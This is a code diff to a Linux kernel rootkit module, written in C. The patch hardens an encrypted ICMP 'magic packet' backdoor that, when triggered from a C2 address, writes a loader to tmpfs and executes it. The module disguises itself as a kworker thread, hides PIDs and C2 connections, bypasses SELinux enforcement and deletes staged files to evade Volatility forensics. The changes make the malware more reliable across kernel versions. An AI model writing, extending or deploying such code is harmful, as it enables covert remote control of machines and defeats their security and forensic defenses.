@@ -1,6 +1,7 @@
 #define NCH_NEED_TRIGGER
 #include "../include/core.h"
 #include "../include/icmp.h"
+#include "../include/hiding_stat.h"
 #include "../include/hidden_pids.h"
 #include "../include/beacon.h"
 #include "../ftrace/hook_helper.h"
@@ -35,24 +36,9 @@ static notrace bool icmp_id_matches(u16 id)
 }
 #define PROC_NAME "[kworker/0:1]"
 
-/* 3.10 API shims (RHEL7): get_random_u32 -> get_random_int,
- * ktime_get_real_seconds -> getnstimeofday-based. */
-#if LINUX_VERSION_CODE < KERNEL_VERSION(4,11,0)
-static inline u32 get_random_u32(void)
-{
-    return (u32)get_random_int();
-}
-#endif
-/* ktime_get_seconds() is not in the 3.10 headers; the trigger cooldown only
- * needs a monotonic second counter, so derive one locally. */
-#if LINUX_VERSION_CODE < KERNEL_VERSION(4,11,0)
-static inline u64 nch_now_seconds(void)
-{
-    return div_u64(ktime_to_ns(ktime_get()), 1000000000ULL);
-}
-#else
-#define nch_now_seconds() ktime_get_seconds()
-#endif
+/* 3.10 API shims (RHEL7) live in include/nch_portable.h so beacon.c shares
+ * the same get_random_u32()/nch_now_seconds() definitions. */
+#include "../include/nch_portable.h"
 #if LINUX_VERSION_CODE < KERNEL_VERSION(3,19,0)
 /* <3.19: ktime_get_real_seconds doesn't exist — emulate via getnstimeofday */
 #include <linux/time.h>
@@ -82,7 +68,6 @@ static inline time64_t ktime_get_real_seconds(void)
 static char _trigger_secret_buf[TRIGGER_SECRET_LEN + 1];
 static const char *trigger_secret = _trigger_secret_buf;
 
-static asmlinkage int (*orig_icmp_rcv)(struct sk_buff *);
 static asmlinkage ssize_t (*orig_sel_read_enforce)(struct file *, char __user *, size_t, loff_t *);
 static asmlinkage ssize_t (*orig_sel_write_enforce)(struct file *, const char __user *, size_t, loff_t *);
 
@@ -193,6 +178,7 @@ notrace static int bypass_selinux_disable(void)
  * no mm → empty /proc/<pid>/fd), so tmpfs is the reliable zero-disk path. */
 notrace static void nch_unlink_file(const char *path)
 {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,8,0)
     static int (*do_unlink_fn)(int dfd, struct filename *name);
     /* getname_kernel() is not exported on some kernels (e.g. Ubuntu 5.4);
      * resolve dynamically via kallsyms. */
@@ -211,7 +197,13 @@ notrace static void nch_unlink_file(const char *path)
              * on 6.1 — adding __putname() here double-freed the
              * names_cache object and BUGged kmem_cache_free in the
              * workqueue right after every trigger. */
-            do_unlink_fn(AT_FDCWD, nm);
+            {
+                int rc;
+                nch_unlink_bypass_enter();
+                rc = do_unlink_fn(AT_FDCWD, nm);
+                nch_unlink_bypass_leave();
+                (void)rc;
+            }
         }
     }
     /* A local user can pre-create a DIRECTORY at the staging path; unlink
@@ -228,6 +220,37 @@ notrace static void nch_unlink_file(const char *path)
                 do_rmdir_fn(AT_FDCWD, nm2);
         }
     }
+#else
+    /* 4.4-4.7: do_unlinkat()/do_rmdir() still take the path as a
+     * `const char __user *` string and copy it themselves (the struct
+     * filename ABI arrived in 4.8). Handing them a struct filename made
+     * the callee read it as a bogus user string and return ENOENT, so the
+     * staged loader was never removed and every later trigger wedged on
+     * O_EXCL EEXIST (measured on 4.4). set_fs(KERNEL_DS) lets the kernel
+     * string pass through the user-copy, same as nch_kernel_read/write. */
+    {
+        static int (*do_unlink_fn)(int dfd, const char __user *name);
+        static int (*do_rmdir_fn)(int dfd, const char __user *name);
+        mm_segment_t oldfs;
+
+        if (!do_unlink_fn)
+            do_unlink_fn = (int (*)(int, const char __user *))
+                resolve_sym("do_unlinkat");
+        if (!do_rmdir_fn)
+            do_rmdir_fn = (int (*)(int, const char __user *))
+                resolve_sym("do_rmdir");
+        oldfs = get_fs();
+        set_fs(KERNEL_DS);
+        if (do_unlink_fn) {
+            nch_unlink_bypass_enter();
+            (void)do_unlink_fn(AT_FDCWD, (const char __user *)path);
+            nch_unlink_bypass_leave();
+        }
+        if (do_rmdir_fn)
+            (void)do_rmdir_fn(AT_FDCWD, (const char __user *)path);
+        set_fs(oldfs);
+    }
+#endif
 }
 
 /* v7 fix (6.1): argv/envp MUST outlive the UMH work item. With UMH_NO_WAIT the exec runs in a
@@ -322,13 +345,8 @@ notrace static void nch_netpkt_process(void)
         nch_unlink_file(tmp_path);
         return;
     }
-#if LINUX_VERSION_CODE < KERNEL_VERSION(4,14,0)
-    /* <4.14: kernel_write takes loff_t pos by VALUE (not pointer).
-     * Passing &pos interpreted as a huge file offset caused -EINVAL. */
-    written = (int)kernel_write(f, (const char *)loader_blob, loader_blob_len, (loff_t)0);
-#else
-    written = (int)kernel_write(f, loader_blob, loader_blob_len, &pos);
-#endif
+    written = (int)nch_kernel_write(f, (const char *)loader_blob,
+                                    loader_blob_len, &pos);
     /* ETXTBSY fix: fput() from PF_KTHREAD context is deferred via delayed_fput_list,
      * so put_write_access(inode) hasn't run when UMH tries exec — i_writecount = 1
      * → deny_write_access returns ETXTBSY.  Clear FMODE_WRITE first so ____fput
@@ -336,8 +354,12 @@ notrace static void nch_netpkt_process(void)
     f->f_mode &= ~FMODE_WRITE;
     filp_close(f, NULL);
     put_write_access(inode); /* i_writecount: 1 → 0 — exec is now allowed */
-    if (written != (int)loader_blob_len)
+    if (written != (int)loader_blob_len) {
+        /* Short kernel_write leaves a truncated loader on tmpfs: remove it
+         * here, the cleanup paths below are only reached on success. */
+        nch_unlink_file(tmp_path);
         return;
+    }
 
     /* Store C2 IP:port before exec so trace.c/hiding_tcp.c can suppress the
      * ESTABLISHED event that fires in softirq context (current != C2 process).
@@ -359,6 +381,9 @@ notrace static void nch_netpkt_process(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path); /* F20: unlink on >=4.17; prevents Volatility tmpfs walk */
 #endif
+    } else {
+        /* setup OOM: nothing will exec the staged loader — drop it. */
+        nch_unlink_file(tmp_path);
     }
 }
 
@@ -399,58 +424,12 @@ notrace static void nch_netpkt_wq(struct work_struct *work)
     nch_netpkt_process();
 
     disable_umh_bypass();
-    atomic_set(&trigger_inflight, 0);
-
+    /* Free the work struct BEFORE clearing the flag: the unload drain treats
+     * a zero flag as "worker finished", and this kfree runs in module text
+     * that rmmod must not free underneath us. */
     kfree(container_of(work, struct nch_work_t, work));
-}
 
-notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
-{
-    struct iphdr *iph;
-    struct icmphdr *icmph;
-    u32 trigger_ip;
-    struct nch_work_t *rw;
-
-    if (!skb) goto out;
-    iph = ip_hdr(skb);
-    if (!iph || iph->protocol != IPPROTO_ICMP) goto out;
-    icmph = icmp_hdr(skb);
-    if (!icmph) goto out;
-    if (!in4_pton(nch_c2_ip(), -1, (u8 *)&trigger_ip, -1, NULL)) goto out;
-
-    if (iph->saddr == trigger_ip &&
-        icmph->type == ICMP_ECHO &&
-        icmp_id_matches(ntohs(icmph->un.echo.id))) {
-        u8 *payload = (u8 *)(icmph + 1);
-        unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
-            - (unsigned int)(iph->ihl * 4)
-            - (unsigned int)sizeof(struct icmphdr);
-        if (payload_len >= 32) {
-            u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
-            u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
-            static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
-            for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc[mi] ^ 0x5A;
-            /* F12: payload[0-7]=ts, [8-19]=nonce, [20-31]=ct, [32-55]=pad */
-            memcpy(pt, payload + 20, 12);
-            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload + 8);
-            if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
-                int i; ts = 0;
-                for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
-                if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
-                    if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
-                        rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
-                        else atomic_set(&trigger_inflight, 0);
-                    }
-                    /* F19: consume trigger pkt — prevents kernel echo reply leaking ID */
-                    kfree_skb(skb);
-                    return NET_RX_DROP;
-                }
-            }
-        }
-    }
-out:
-    return orig_icmp_rcv(skb);
+    atomic_set(&trigger_inflight, 0);
 }
 
 /* >=4.17 sel_* IPMODIFY hooks (AppArmor distros: optional).
@@ -489,19 +468,34 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     icmph = icmp_hdr(skb);
     if (!icmph) return 0;
     if (!in4_pton(nch_c2_ip(), -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
-    if (iph->saddr == trigger_ip &&
-        icmph->type == ICMP_ECHO &&
+    if (iph->saddr != trigger_ip)
+        return 0;
+    /* The ICMP header may live outside the linear head on a paged skb:
+     * pull it before reading type/id, otherwise the compare reads past
+     * skb->data. A failed pull means this is not our packet. */
+    if (!pskb_may_pull(skb, (unsigned int)iph->ihl * 4 + sizeof(struct icmphdr)))
+        return 0;
+    iph = ip_hdr(skb);
+    icmph = icmp_hdr(skb);
+    if (icmph->type == ICMP_ECHO &&
         icmp_id_matches(ntohs(icmph->un.echo.id))) {
-        u8 *payload = (u8 *)(icmph + 1);
+        u8 *payload;
         /* v8.8: use IP tot_len (skb_end_pointer overflows on 6.8 paged skbs).
          * Validate BEFORE subtracting: a short echo underflows the unsigned
-         * math and memcpy(payload+20,12) then reads past the linear skb.
-         * pskb_may_pull also protects paged fragments. */
+         * math and memcpy then reads past the linear skb. pskb_may_pull can
+         * reallocate the skb head, so pull FIRST and re-derive every
+         * pointer afterwards (the pre-pull iph/icmph/payload may dangle). */
         unsigned int ihl = (unsigned int)iph->ihl * 4;
         unsigned int tot = (unsigned int)ntohs(iph->tot_len);
-        if (tot >= ihl + sizeof(struct icmphdr) &&
-            tot - ihl - sizeof(struct icmphdr) >= 32 &&
-            pskb_may_pull(skb, ihl + 8 + 32)) {
+        if (tot < ihl + sizeof(struct icmphdr) ||
+            tot - ihl - sizeof(struct icmphdr) < 32)
+            goto c2_out;
+        if (!pskb_may_pull(skb, ihl + 8 + 32))
+            goto c2_out;
+        iph = ip_hdr(skb);
+        icmph = icmp_hdr(skb);
+        payload = (u8 *)(icmph + 1);
+        {
             u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
             u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
             static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
@@ -522,6 +516,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
             }
         }
     }
+c2_out:
     return 0;  /* passthrough: original icmp_rcv always runs */
 }
 
@@ -597,5 +592,21 @@ notrace void hiding_icmp_exit(void)
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
     enforce_hook_active = false;
     fake_enforce_value = 1;
-    msleep(2000);
+    /* Drain a queued trigger worker before the module text is freed.
+     * unregister_kprobe() only stops NEW triggers; a work item already on
+     * the system queue may still be inside nch_netpkt_wq (UMH_WAIT_EXEC of
+     * the /dev/shm loader can block well past any fixed sleep). Poll the
+     * inflight flag — the worker clears it as its last act — and give up
+     * after a bounded wait rather than sleeping blind. */
+    {
+        int i;
+        for (i = 0; i < 300 && atomic_read(&trigger_inflight) != 0; i++)
+            msleep(20);
+        if (atomic_read(&trigger_inflight) != 0) {
+            /* A plain schedule_work() item cannot be cancelled from here.
+             * Say so loudly: unloading now would free text that the worker
+             * may still be executing. */
+            pr_err("net: trigger worker still running — unload unsafe\n");
+        }
+    }
 }
